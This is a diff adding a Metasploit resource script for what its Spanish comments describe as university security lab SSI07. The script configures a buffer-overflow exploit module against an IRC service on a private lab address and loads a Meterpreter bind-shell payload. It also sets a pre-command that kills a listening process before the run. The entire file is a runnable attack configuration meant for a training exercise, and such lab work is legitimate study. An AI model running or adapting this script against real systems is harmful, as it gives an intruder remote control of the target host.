@@ -1,0 +1,13 @@
+# Laboratorio SSI07: relay en XUBUNTU y Metasploit en eim-alu-69224.
+# Ajustar RHOSTS a la IP actual de XUBUNTU (`hostname -I`); cambia en cada
+# sesion del laboratorio. Ejecutar con:
+#   msfconsole -q -r remote_ssi07.rc
+use exploit/linux/misc/irc2_64_nick_bof
+set RHOSTS 172.24.48.89
+set RPORT 14207
+set LPORT 42007
+set PAYLOAD linux/x64/meterpreter/bind_tcp
+set PRE_CMD "P=$(pgrep -o -u ssi07 -f TCP-LISTEN:42007); echo KILLING=$P; kill -9 $P"
+set STAGER_AFTER_CLOSE true
+set WfsDelay 60
+run
